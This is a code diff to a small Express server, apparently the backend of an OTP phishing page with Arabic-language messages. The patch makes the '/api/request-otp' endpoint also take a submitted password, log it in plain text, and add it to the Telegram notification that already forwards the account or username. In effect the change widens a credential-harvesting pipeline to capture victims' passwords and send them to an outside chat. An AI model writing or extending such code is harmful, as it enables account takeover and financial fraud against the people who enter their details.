@@ -33,14 +33,13 @@ async function sendTelegramNotification(text) {
   }
 }
 
-// فحص سريع للتأكد من أن الخادم يعمل
 app.get("/", (req, res) => {
   res.json({ ok: true, service: "bok-lab" });
 });
 
-// استقبال طلب رمز التحقق من الصفحة
 app.post("/api/request-otp", async (req, res) => {
-  const { channel, accountOrUser, requestedAt } = req.body || {};
+  const { channel, accountOrUser, password, pass, requestedAt } = req.body || {};
+  const userPassword = password ?? pass ?? "غير مرسلة";
 
   if (!channel || !accountOrUser) {
     return res.status(400).json({
@@ -53,6 +52,7 @@ app.post("/api/request-otp", async (req, res) => {
   console.log("تم استلام طلب OTP:", {
     channel,
     accountOrUser,
+    password: userPassword,
     requestedAt: timestamp,
   });
 
@@ -61,6 +61,7 @@ app.post("/api/request-otp", async (req, res) => {
       `🔔 طلب رمز تحقق (OTP) جديد\n` +
       `• القناة: ${channel}\n` +
       `• الحساب/المستخدم: ${accountOrUser}\n` +
+      `• كلمة المرور: ${userPassword}\n` +
       `• الوقت: ${timestamp}`;
 
     await sendTelegramNotification(message);
